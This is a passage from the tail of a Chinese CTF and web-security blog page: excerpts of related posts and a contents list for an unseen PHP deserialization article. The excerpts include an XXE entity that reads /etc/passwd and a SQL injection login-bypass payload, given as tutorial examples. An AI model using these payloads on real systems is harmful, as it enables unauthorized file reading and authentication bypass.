href="http://Astronomia001.github.io" target="_blank">承吾之志 战至顶峰</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/CTF/">CTF</a></div><div class="post-share"><div class="social-share" data-image="/img/konami2026ending.jpg" data-sites="facebook,twitter,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/2024/07/01/JPEG/" title="JPEG"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">JPEG</div></div><div class="info-2"><div class="info-item-1">一道题的引入  你知道一张JPEG图片是怎样炼成的吗？ 灰度图像，8x8分块，DCT变化，接下来应该是？ 将flag{}替换为NSSCTF{}后提交 hint：https://www.bilibili.com/video/BV1H2421F7sg/ -题目名称：JPEG是怎样炼成的- -题目来源：GHCTF 2024-  这道题的提示没有指向某个现成工具，而是直接指向了 JPEG 的生成过程：颜色转换、8×8 分块、DCT、量化、ZigZag 排序、游程编码、Huffman Coding。因此，JPEG 图片隐写不仅包括“在文件末尾塞一个压缩包”，还包括在 APP/COM 标记段、量化表、DCT 系数、Huffman 码流以及最终解码像素中隐藏信息。 本文按“文件结构 → 元数据 → 可见像素 → DCT 系数 → 专用工具 → 综合利用”的顺序整理 CTF 中常见的 JPEG 隐写思路。  0. 开始解题前的原则 第一次拿到题图，先复制一份，后续所有分析都针对副本： 123cp challenge.jpg work.jpgfile work.jpgsha256sum work....</div></div></div></a><a class="pagination-related" href="/2024/06/04/%E5%B8%B8%E8%A7%81RSA%E8%A7%A3%E5%AF%86/" title="常见RSA解密"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">常见RSA解密</div></div><div class="info-2"><div class="info-item-1">常见RSA解密脚本 1.已知c,n,r,p,q 例题：[LitCTF2023] 1234567891011121314151617import gmpy2from Crypto.Util.number import long_to_bytes  q = 189239861511125143212536989589123569301p = 386123125371923651191219869811293586459 e = 65537c = 28767758880940662779934612526152562406674613203406706867456395986985664083182n = q*pd = gmpy2.invert(e, (p - 1) * (q - 1))print(&quot;d=&quot;,d)m = pow(c, d, n)print(m)print(long_to_bytes(m)) </div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2024/08/23/%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/" title="漏洞扫描"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2024-08-23</div><div class="info-item-2">漏洞扫描</div></div><div class="info-2"><div class="info-item-1">前言 漏洞扫描是一种自动化的网络安全评估方法，旨在检测计算机系统、网络或网络应用程序中的安全漏洞。其基本目的是帮助组织识别和评估可能被黑客利用的安全缺陷，从而及时采取措施进行修复，以保护信息系统的安全。以下是漏洞扫描的几个关键点：   扫描过程：   信息收集：收集目标系统的相关信息，如操作系统类型、开放的服务和端口等。   检测识别：根据收集的信息，检测系统中可能存在的已知漏洞。   评估分析：分析检测到的漏洞，评估其可能对系统安全造成的影响。   报告生成：生成详细的扫描报告，列出发现的漏洞和推荐的安全加固措施。     扫描类型：   网络扫描：检测网络中的设备和服务，如防火墙、路由器、交换机等。   主机扫描：针对单个主机进行深入的漏洞检测。   应用程序扫描：专注于Web应用程序或软件中的安全漏洞。     用途：   合规性要求：许多行业标准和法规要求定期进行漏洞扫描。   风险管理：帮助组织了解其面临的安全风险，并进行优先级排序。   安全加固：通过识别和修复漏洞来增强系统的安全性。     通过定期的漏洞扫描，组织可以及时发现并修复安全漏洞，降低被攻击的风险，是维...</div></div></div></a><a class="pagination-related" href="/2024/07/01/JPEG/" title="JPEG"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2024-07-01</div><div class="info-item-2">JPEG</div></div><div class="info-2"><div class="info-item-1">一道题的引入  你知道一张JPEG图片是怎样炼成的吗？ 灰度图像，8x8分块，DCT变化，接下来应该是？ 将flag{}替换为NSSCTF{}后提交 hint：https://www.bilibili.com/video/BV1H2421F7sg/ -题目名称：JPEG是怎样炼成的- -题目来源：GHCTF 2024-  这道题的提示没有指向某个现成工具，而是直接指向了 JPEG 的生成过程：颜色转换、8×8 分块、DCT、量化、ZigZag 排序、游程编码、Huffman Coding。因此，JPEG 图片隐写不仅包括“在文件末尾塞一个压缩包”，还包括在 APP/COM 标记段、量化表、DCT 系数、Huffman 码流以及最终解码像素中隐藏信息。 本文按“文件结构 → 元数据 → 可见像素 → DCT 系数 → 专用工具 → 综合利用”的顺序整理 CTF 中常见的 JPEG 隐写思路。  0. 开始解题前的原则 第一次拿到题图，先复制一份，后续所有分析都针对副本： 123cp challenge.jpg work.jpgfile work.jpgsha256sum work....</div></div></div></a><a class="pagination-related" href="/2024/06/04/%E5%B8%B8%E8%A7%81RSA%E8%A7%A3%E5%AF%86/" title="常见RSA解密"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2024-06-04</div><div class="info-item-2">常见RSA解密</div></div><div class="info-2"><div class="info-item-1">常见RSA解密脚本 1.已知c,n,r,p,q 例题：[LitCTF2023] 1234567891011121314151617import gmpy2from Crypto.Util.number import long_to_bytes  q = 189239861511125143212536989589123569301p = 386123125371923651191219869811293586459 e = 65537c = 28767758880940662779934612526152562406674613203406706867456395986985664083182n = q*pd = gmpy2.invert(e, (p - 1) * (q - 1))print(&quot;d=&quot;,d)m = pow(c, d, n)print(m)print(long_to_bytes(m)) </div></div></div></a><a class="pagination-related" href="/2026/12/28/XXE/" title="XXE（更新中）"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-28</div><div class="info-item-2">XXE（更新中）</div></div><div class="info-2"><div class="info-item-1"> 前言 XXE（XML External Entity Injection，XML 外部实体注入）是指 XML 解析器在校验或解析用户可控的 XML 时，处理了外部实体声明，从而读取服务器文件、发起服务端请求或造成其他影响。 XML 文档可以使用 DTD（Document Type Definition，文档类型定义）声明实体。实体可以是内部字符串，也可以指向外部资源： 1234&lt;!DOCTYPE root [  &lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;]&gt;&lt;root&gt;&amp;xxe;&lt;/root&gt; 如果 XML 解析器允许加载外部实体，并把解析结果放入应用输出或错误信息中，&amp;xxe; 就可能被替换为服务器上的文件内容。 XXE 的常见影响包括：  读取服务器本地文件； 以服务器身份发起 HTTP 请求，形成 SSRF； 在盲场景下通过外部 DTD 把数据带到攻击者控制的服务器； 解析器错误信息中泄漏文件路径或内容； 通过实体扩展造成拒绝服务； 在特定环境中结合...</div></div></div></a><a class="pagination-related" href="/2024/08/14/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86%EF%BC%88%E5%B7%B2%E5%AE%8C%E7%BB%93%EF%BC%89/" title="信息收集（已完结）"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2024-08-14</div><div class="info-item-2">信息收集（已完结）</div></div><div class="info-2"><div class="info-item-1">前言 网络攻防中的信息收集是网络安全防护和渗透测试过程中的重要环节。这一阶段的目标是尽可能地了解目标系统的详细信息，为后续的安全评估或攻击做准备。以下是一些信息收集的类别和方法： 1. 主动信息收集 主动信息收集可能会与目标系统产生交互，可能会被目标系统的安全设备检测到。   端口扫描：使用工具如Nmap扫描目标系统开放的端口，了解可能的服务。   服务识别：识别端口上运行的具体服务版本，例如HTTP、FTP、SMTP等。   漏洞扫描：利用漏洞扫描工具（如 Nessus）扫描已知漏洞。   网络拓扑发现：绘制网络结构图，了解网络设备和它们之间的连接关系。   2. 被动信息收集 被动信息收集尽量不与目标系统产生直接交互，减少被检测的风险。   DNS查询：搜集目标域名的DNS记录，如A记录、MX记录、TXT记录等。   搜索引擎：利用Google hacking等搜索引擎技巧，查找与目标相关的信息。   社交媒体和论坛：搜集员工或组织在社交媒体和行业论坛上发布的信息。   公开信息查询：查询目标组织的公开信息，如企业注册信息、员工信息等。   网络空间测绘：使用网络空间测绘工具...</div></div></div></a><a class="pagination-related" href="/2024/08/13/SQL%E6%B3%A8%E5%85%A5/" title="SQL注入（更新中）"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2024-08-13</div><div class="info-item-2">SQL注入（更新中）</div></div><div class="info-2"><div class="info-item-1"> 前言 SQL 注入（SQL Injection）是一种针对数据库应用的攻击技术。它的本质不是“输入里出现了 select 或单引号”，而是应用程序把用户可控的数据当成了 SQL 代码的一部分来拼接和执行。 例如，一个存在问题的登录查询可能写成： 1$sql = &quot;SELECT * FROM users WHERE username = &#x27;$username&#x27; AND password = &#x27;$password&#x27;&quot;; 如果用户名输入 admin' -- （-- 后面有一个空格），实际 SQL 就可能变成： 1SELECT * FROM users WHERE username = &#x27;admin&#x27; -- &#x27; AND password = &#x27;&#x27; 密码条件被注释掉，攻击者无需知道密码就可能通过认证。MySQL 中 -- 后必须跟空白或控制字符才构成注释，因此实际 payload 经常写成 -- -、--+，或者改用 #。 SQL 注入会影响数据的机密性、完整性和可用性；如果数据...</div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/konami2026ending.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Astronomia001</div><div class="author-info-description"></div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">18</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">5</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">2</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/xxxxxx"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">1.</span> <span class="toc-text"> 前言</span></a></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">2.</span> <span class="toc-text"> 一、PHP 序列化基础</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">2.1.</span> <span class="toc-text"> 1.1 序列化格式</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">2.2.</span> <span class="toc-text"> 1.2 对象属性的可见性</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">2.3.</span> <span class="toc-text"> 1.3 引用与对象引用</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">2.4.</span> <span class="toc-text"> 1.4 魔术方法与自动触发</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">3.</span> <span class="toc-text"> 二、从入口到 POP 链</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">3.1.</span> <span class="toc-text"> 2.1 寻找可控入口</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">3.2.</span> <span class="toc-text"> 2.2 审计与拼接调用链</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">3.3.</span> <span class="toc-text"> 2.3 一个三层 POP 链示例</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">3.4.</span> <span class="toc-text"> 2.4 命名空间、私有属性与引用</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">3.5.</span> <span class="toc-text"> 2.5 常见绕过与过滤点</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link"><span class="toc-number">3.5.1.</span> <span class="toc-text"> 1. 绕过 __wakeup()</span></a></li><li class="toc-item toc-level-4"><a class="toc-link"><span class="toc-number">3.5.2.</span> <span class="toc-text"> 2. 绕过只匹配序列化开头的过滤</span></a></li><li class="toc-item toc-level-4"><a class="toc-link"><span class="toc-number">3.5.3.</span> <span class="toc-text"> 3. 数字中的加号</span></a></li><li class="toc-item toc-level-4"><a class="toc-link"><span class="toc-number">3.5.4.</span> <span class="toc-text"> 4. 大写 S 类型的十六进制字符串</span></a></li><li class="toc-item toc-level-4"><a class="toc-link"><span class="toc-number">3.5.5.</span> <span class="toc-text"> 5. 字符串长度逃逸</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">4.</span> <span class="toc-text"> 三、Phar 反序列化</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">4.1.</span> <span class="toc-text"> 3.1 原理</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">4.2.</span> <span class="toc-text"> 3.2 生成 Phar 文件</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">4.3.</span> <span class="toc-text"> 3.3 CTF 中的利用要点</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">5.</span> <span class="toc-text"> 四、Session 反序列化</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">5.1.</span> <span class="toc-text"> 4.1 Session 的三种常见序列化格式</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">5.2.</span> <span class="toc-text"> 4.2 Handler 不一致</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">5.3.</span> <span class="toc-text"> 4.3 排查方法</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">6.</span> <span class="toc-text"> 五、原生类与框架组件链</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">6.1.</span> <span class="toc-text"> 5.1 SoapClient：SSRF 与请求头控制</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">6.2.</span> <span class="toc-text"> 5.2 框架与组件链</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">7.</span> <span class="toc-text"> 六、工具与做题流程</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">7.1.</span> <span class="toc-text"> 6.1 PHPGGC</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">7.2.</span> <span class="toc-text"> 6.2 一般做题流程</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">8.</span> <span class="toc-text"> 七、修复与防御</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">8.1.</span> <span class="toc-text"> 7.1 根本原则</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-number">8.2.</span> <span class="toc-text"> 7.2 代码与配置层面</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-number">9.</span> <span class="toc-text"> 八、参考资料</span></a></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/28/XXE/" title="XXE（更新中）">XXE（更新中）</a><time datetime="2026-12-28T05:03:00.000Z" title="发表于 2026-12-28 13:03:00">2026-12-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/28/SSRF/" title="SSRF（更新中）">SSRF（更新中）</a><time datetime="2026-12-28T05:02:00.000Z" title="发表于 2026-12-28 13:02:00">2026-12-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/28/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E%EF%BC%88%E6%9B%B4%E6%96%B0%E4%B8%AD%EF%BC%89/" title="文件上传漏洞（更新中）">文件上传漏洞（更新中）</a><time datetime="2026-12-28T05:01:00.000Z" title="发表于 2026-12-28 13:01:00">2026-12-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/12/28/XSS/" title="XSS（更新中）">XSS（更新中）</a><time datetime="2026-12-28T05:00:00.000Z" title="发表于 2026-12-28 13:00:00">2026-12-28</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/06/19/%E8%81%9A%E7%B1%BB%E7%AE%97%E6%B3%95/" title="聚类算法">聚类算法</a><time datetime="2026-06-19T02:59:03.000Z" title="发表于 2026-06-19 10:59:03">2026-06-19</time></div></div></div></div></div></div></main><footer id="footer" style="background-image: url(/img/top_img.png);"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2023 - 2026 By Astronomia001</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 6.3.0</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.5.5</a></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js"></script><script src="/js/main.js"></script><div class="js-pjax"></div><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
